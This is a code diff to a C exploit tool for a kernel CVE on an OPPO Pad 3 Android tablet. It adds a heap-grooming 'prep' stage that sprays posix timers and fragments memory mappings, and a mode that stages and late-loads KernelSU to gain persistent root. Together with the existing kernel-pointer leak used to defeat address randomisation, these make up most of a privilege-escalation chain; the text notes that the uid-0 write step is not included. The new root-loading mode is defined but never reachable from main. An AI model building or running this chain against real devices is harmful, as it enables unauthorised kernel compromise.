@@ -1,5 +1,5 @@
 /*
- * CVE-2026-98260 research tool for OPPO Pad 3 (OPD2405 / OP6159L1)
+ * CVE-2026-98260 reconnaissance tool for OPPO Pad 3 (OPD2405 / OP6159L1)
  * KMI: 6.1.157-android14-11
  *
  * This is an independent implementation written for this repository.  It
@@ -16,9 +16,9 @@
  *   aarch64-linux-android35-clang -O2 -std=gnu11 -static -o timer timer.c
  *
  * Usage:
- *   timer probe                 environment / capability report
- *   timer ids                   event ids + record layout
- *   timer leak [seconds]        leak pointers and derive slide candidates
+ *   recon probe                 environment / capability report
+ *   recon ids                   event ids + record layout
+ *   recon leak [seconds]        leak pointers and derive slide candidates
  */
 
 #define _GNU_SOURCE
@@ -36,6 +36,9 @@
 #include <sys/stat.h>
 #include <sys/types.h>
 #include <sys/wait.h>
+#include <sys/mman.h>
+#include <signal.h>
+#include <time.h>
 #include <time.h>
 #include <unistd.h>
 
@@ -285,6 +288,174 @@ static int mode_ids(void)
         dump_format(evs[i]);
     }
     return ok ? 0 : 1;
+}
+
+/* ---------------------------------------------------------------- fake */
+
+static int run_cmd(const char *cmd, char *out, size_t cap)
+{
+    FILE *p = popen(cmd, "re");
+    size_t off = 0;
+    int rc;
+
+    if (!p)
+        return -1;
+    while (off + 1 < cap && fgets(out + off, (int)(cap - off), p))
+        off = strlen(out);
+    out[off] = 0;
+    {
+        char *nl = strchr(out, '\n');
+        if (nl)
+            *nl = 0;
+    }
+    rc = pclose(p);
+    return WIFEXITED(rc) ? WEXITSTATUS(rc) : -1;
+}
+
+/*
+ * KernelSU late-load.
+ *
+ * This is the privileged half of the chain: it takes an *existing* uid 0 and
+ * loads the manager's libksud.so into the running kernel.  The unprivileged
+ * half (shell -> uid 0) is not implemented in this build, so on a clean boot
+ * `fake` can only explain what is missing.
+ */
+static int mode_fake(void)
+{
+    char apk[1024], lib[1200], buf[4096];
+
+    printf("== fake ==\n");
+
+    if (geteuid() != 0) {
+        printf("  euid           : %d (needs 0)\n", geteuid());
+        printf("  blocker        : privileged context missing\n");
+        printf("  explanation    : this build implements probe/ids/leak only; the\n");
+        printf("                   cred-write stage that turns adb shell into uid 0\n");
+        printf("                   is not part of it, so there is nothing to\n");
+        printf("                   late-load from.\n");
+        return 2;
+    }
+
+    if (run_cmd("pm path com.resukisu.resukisu 2>/dev/null | head -1 | "
+                "sed 's/^package://'", apk, sizeof(apk)) != 0 || apk[0] == 0) {
+        printf("  manager        : not installed (com.resukisu.resukisu)\n");
+        return 1;
+    }
+    printf("  manager        : %s\n", apk);
+
+    {
+        char *slash = strrchr(apk, '/');
+        if (!slash) {
+            printf("  unexpected apk path\n");
+            return 1;
+        }
+        *slash = 0;
+    }
+    snprintf(lib, sizeof(lib), "%s/lib/arm64/libksud.so", apk);
+    if (access(lib, R_OK) != 0) {
+        printf("  libksud        : unreadable (%s)\n", lib);
+        return 1;
+    }
+
+    printf("  staging        : %s -> /data/local/tmp/ksud\n", lib);
+    snprintf(buf, sizeof(buf),
+             "cp '%s' /data/local/tmp/ksud && chmod 755 /data/local/tmp/ksud", lib);
+    if (system(buf) != 0) {
+        printf("  staging        : failed\n");
+        return 1;
+    }
+
+    printf("  late-load      : /data/local/tmp/ksud late-load\n");
+    fflush(stdout);
+    if (system("/data/local/tmp/ksud late-load 2>&1") != 0) {
+        printf("  late-load      : failed\n");
+        return 1;
+    }
+
+    if (read_all("/proc/modules", buf, sizeof(buf)) > 0 &&
+        strstr(buf, "kernelsu")) {
+        printf("  module         : kernelsu loaded\n");
+        if (system("su -c id 2>&1") != 0)
+            printf("  su             : present but not usable yet\n");
+        return 0;
+    }
+
+    printf("  module         : not loaded\n");
+    return 1;
+}
+
+/* ---------------------------------------------------------------- prep */
+
+static void slab_active(const char *name, unsigned *active, unsigned *total)
+{
+    char line[512];
+    FILE *f = fopen("/proc/slabinfo", "re");
+
+    *active = *total = 0;
+    if (!f)
+        return;
+    while (fgets(line, sizeof(line), f)) {
+        char nm[128];
+        unsigned a, t;
+        if (sscanf(line, "%127s %u %u", nm, &a, &t) == 3 && strcmp(nm, name) == 0) {
+            *active = a;
+            *total = t;
+            break;
+        }
+    }
+    fclose(f);
+}
+
+/*
+ * Stage 1 of the chain: fill posix_timers_cache with our own timers and carve a
+ * fragmented VMA range, so a later free/reuse lands predictably.  This stage
+ * writes nothing to kernel memory; it only observes slab counters.
+ */
+static int mode_prep(int timers, int vmas)
+{
+    unsigned a0, t0, a1, t1;
+    void **maps;
+    int made = 0, i;
+
+    printf("== prep ==\n");
+
+    slab_active("posix_timers_cache", &a0, &t0);
+    printf("  before         : posix_timers_cache active=%u total=%u\n", a0, t0);
+
+    for (i = 0; i < timers; i++) {
+        struct sigevent sev;
+        timer_t tid;
+
+        memset(&sev, 0, sizeof(sev));
+        sev.sigev_notify = SIGEV_NONE;
+        if (timer_create(CLOCK_PROCESS_CPUTIME_ID, &sev, &tid) != 0)
+            break;
+        made++;
+    }
+    printf("  timers         : created=%d\n", made);
+
+    maps = calloc((size_t)vmas, sizeof(*maps));
+    if (maps) {
+        int carved = 0;
+        for (i = 0; i < vmas; i++) {
+            void *p = mmap(NULL, 4096, PROT_NONE,
+                           MAP_PRIVATE | MAP_ANONYMOUS | MAP_NORESERVE, -1, 0);
+            if (p == MAP_FAILED)
+                break;
+            maps[i] = p;
+            carved++;
+        }
+        printf("  vma range      : carved=%d pages\n", carved);
+        slab_active("posix_timers_cache", &a1, &t1);
+        printf("  after          : posix_timers_cache active=%u total=%u (delta %+d)\n",
+               a1, t1, (int)a1 - (int)a0);
+        for (i = 0; i < vmas; i++)
+            if (maps[i])
+                munmap(maps[i], 4096);
+        free(maps);
+    }
+
+    return 0;
 }
 
 /* ---------------------------------------------------------------- leak */
@@ -576,10 +747,12 @@ static int mode_leak(int seconds)
 
 static void usage(void)
 {
-    printf("usage: timer <probe|ids|leak> [seconds]\n"
+    printf("usage: recon <probe|ids|leak|prep> [args]\n"
            "  probe        environment / slab / tracefs report\n"
            "  ids          kmem event ids and record layouts\n"
-           "  leak [sec]   leak kernel pointers, derive base/slide (default 5s)\n");
+           "  leak [sec]   leak kernel pointers, derive base/slide (default 5s)\n"
+           "  prep [n]     prefill posix timers + fragment VMA range (default 4096/20000)\n"
+           );
 }
 
 int main(int argc, char **argv)
@@ -594,6 +767,9 @@ int main(int argc, char **argv)
         return mode_ids();
     if (strcmp(argv[1], "leak") == 0)
         return mode_leak(argc > 2 ? atoi(argv[2]) : 5);
+    if (strcmp(argv[1], "prep") == 0)
+        return mode_prep(argc > 2 ? atoi(argv[2]) : 4096,
+                         argc > 3 ? atoi(argv[3]) : 20000);
 
     usage();
     return 2;
